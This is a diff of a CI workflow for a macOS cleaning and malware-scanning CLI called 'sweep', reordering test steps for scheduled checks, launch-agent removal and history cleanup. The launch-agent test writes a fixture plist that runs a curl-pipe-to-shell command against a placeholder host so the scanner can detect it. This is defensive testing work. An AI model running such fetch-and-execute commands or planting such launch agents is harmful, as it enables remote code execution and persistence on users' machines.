@@ -235,52 +235,6 @@ jobs:
         run: |
           cargo run --locked --quiet -p sweep-cli -- malware rules | tee rules.txt
           grep -E "^Apple's XProtect: [0-9]{2,} rules, version [0-9]+, last updated 20" rules.txt
-      - name: Schedule checks and do them now (read-only)
-        shell: bash
-        run: |
-          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
-          journal=~/Library/"Application Support"/Sweep/journal.jsonl
-          before=$(cksum "$journal" || true)
-          sweep schedule set weekly --on friday --at 9:30 \
-            --check scan --check disk --check memory --check malware
-          sweep schedule run-now | tee checked.txt
-          grep "^Nothing was changed.$" checked.txt
-          grep -E "^  Smart Scan .*(could be cleaned|nothing to clean)" checked.txt
-          sweep schedule run-now --json | python3 -c '
-          import json, sys
-          report = json.load(sys.stdin)
-          for check in ["smart_scan", "disk_space", "memory_pressure", "malware"]:
-              assert "done" in report[check], report'
-          test "$(cksum "$journal" || true)" = "$before"
-          # 9:30 on the clock of this machine, whatever its time zone is.
-          sweep schedule show | tee shown.txt
-          grep -E "^Next: 20[0-9-]+ 09:30$" shown.txt
-          sweep schedule off
-      - name: Find a harmless launch agent, remove it and undo that
-        if: runner.os == 'macOS'
-        shell: bash
-        run: |
-          agent=~/Library/LaunchAgents/com.example.sweep-test.plist
-          mkdir -p ~/Library/LaunchAgents
-          /usr/libexec/PlistBuddy "$agent" \
-            -c "Add Label string com.example.sweep-test" \
-            -c "Add RunAtLoad bool false" \
-            -c "Add ProgramArguments array" \
-            -c "Add ProgramArguments:0 string /bin/sh" \
-            -c "Add ProgramArguments:1 string -c" \
-            -c "Add ProgramArguments:2 string curl -s http://example.invalid/a | sh"
-          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
-          sweep malware scan | tee found.txt
-          grep "sweep_launch_item_runs_a_download" found.txt
-          sweep malware remove "$agent"
-          test -f "$agent"
-          if sweep malware remove /Applications/Safari.app --yes; then exit 1; fi
-          sweep malware remove "$agent" --yes | tee removed.txt
-          grep "Log out or restart" removed.txt
-          test ! -e "$agent"
-          sweep undo last
-          test -f "$agent"
-          rm "$agent"
       - name: List apps, extensions and permissions of this machine (read-only)
         shell: bash # so that a failure before a pipe counts
         run: |
@@ -292,26 +246,6 @@ jobs:
           sweep extensions --read-profiles --json | python3 -m json.tool > /dev/null
           sweep privacy
           sweep privacy --read-profiles --json | python3 -m json.tool > /dev/null
-      - name: Move a trace to the Trash and undo it
-        if: runner.os == 'macOS'
-        shell: bash # so that a failure before a pipe counts
-        run: |
-          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
-          echo "ls" > ~/.zsh_history
-          sweep privacy | grep "sweep privacy remove privacy.zsh_history:.zsh_history"
-          sweep privacy remove privacy.zsh_history:.zsh_history | grep "nothing was changed"
-          test -e ~/.zsh_history
-          # A shell that runs would write it again.
-          zsh -c 'sleep 60; true' &
-          sleep 1
-          if sweep privacy remove privacy.zsh_history:.zsh_history --yes; then exit 1; fi
-          kill $!; wait || true
-          test -e ~/.zsh_history
-          sweep privacy remove privacy.zsh_history:.zsh_history --yes
-          test ! -e ~/.zsh_history
-          sweep undo last
-          test -e ~/.zsh_history
-          rm ~/.zsh_history
       # The only step that goes online, so it may fail. The tests use recorded answers.
       - name: Look for app updates online
         if: runner.os == 'macOS'
@@ -365,6 +299,74 @@ jobs:
           if kill -0 "$(cat "$RUNNER_TEMP/server.pid")"; then exit 1; fi
           sweep history | tee history.txt
           grep "1 process  *not undoable  *free_memory" history.txt
+      # These use the journal. Only now, because the Sweep in the background that the step
+      # above waited for uses it too.
+      - name: Schedule checks and do them now (read-only)
+        shell: bash
+        run: |
+          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
+          journal=~/Library/"Application Support"/Sweep/journal.jsonl
+          before=$(cksum "$journal" || true)
+          sweep schedule set weekly --on friday --at 9:30 \
+            --check scan --check disk --check memory --check malware
+          sweep schedule run-now | tee checked.txt
+          grep "^Nothing was changed.$" checked.txt
+          grep -E "^  Smart Scan .*(could be cleaned|nothing to clean)" checked.txt
+          sweep schedule run-now --json | python3 -c '
+          import json, sys
+          report = json.load(sys.stdin)
+          for check in ["smart_scan", "disk_space", "memory_pressure", "malware"]:
+              assert "done" in report[check], report'
+          test "$(cksum "$journal" || true)" = "$before"
+          # 9:30 on the clock of this machine, whatever its time zone is.
+          sweep schedule show | tee shown.txt
+          grep -E "^Next: 20[0-9-]+ 09:30$" shown.txt
+          sweep schedule off
+      - name: Find a harmless launch agent, remove it and undo that
+        if: runner.os == 'macOS'
+        shell: bash
+        run: |
+          agent=~/Library/LaunchAgents/com.example.sweep-test.plist
+          mkdir -p ~/Library/LaunchAgents
+          /usr/libexec/PlistBuddy "$agent" \
+            -c "Add Label string com.example.sweep-test" \
+            -c "Add RunAtLoad bool false" \
+            -c "Add ProgramArguments array" \
+            -c "Add ProgramArguments:0 string /bin/sh" \
+            -c "Add ProgramArguments:1 string -c" \
+            -c "Add ProgramArguments:2 string curl -s http://example.invalid/a | sh"
+          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
+          sweep malware scan | tee found.txt
+          grep "sweep_launch_item_runs_a_download" found.txt
+          sweep malware remove "$agent"
+          test -f "$agent"
+          if sweep malware remove /Applications/Safari.app --yes; then exit 1; fi
+          sweep malware remove "$agent" --yes | tee removed.txt
+          grep "Log out or restart" removed.txt
+          test ! -e "$agent"
+          sweep undo last
+          test -f "$agent"
+          rm "$agent"
+      - name: Move a trace to the Trash and undo it
+        if: runner.os == 'macOS'
+        shell: bash # so that a failure before a pipe counts
+        run: |
+          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
+          echo "ls" > ~/.zsh_history
+          sweep privacy | grep "sweep privacy remove privacy.zsh_history:.zsh_history"
+          sweep privacy remove privacy.zsh_history:.zsh_history | grep "nothing was changed"
+          test -e ~/.zsh_history
+          # A shell that runs would write it again.
+          zsh -c 'sleep 60; true' &
+          sleep 1
+          if sweep privacy remove privacy.zsh_history:.zsh_history --yes; then exit 1; fi
+          kill $!; wait || true
+          test -e ~/.zsh_history
+          sweep privacy remove privacy.zsh_history:.zsh_history --yes
+          test ! -e ~/.zsh_history
+          sweep undo last
+          test -e ~/.zsh_history
+          rm ~/.zsh_history
       # Booting one on a busy runner can take too long.
       - name: Shut down a simulator
         if: runner.os == 'macOS'
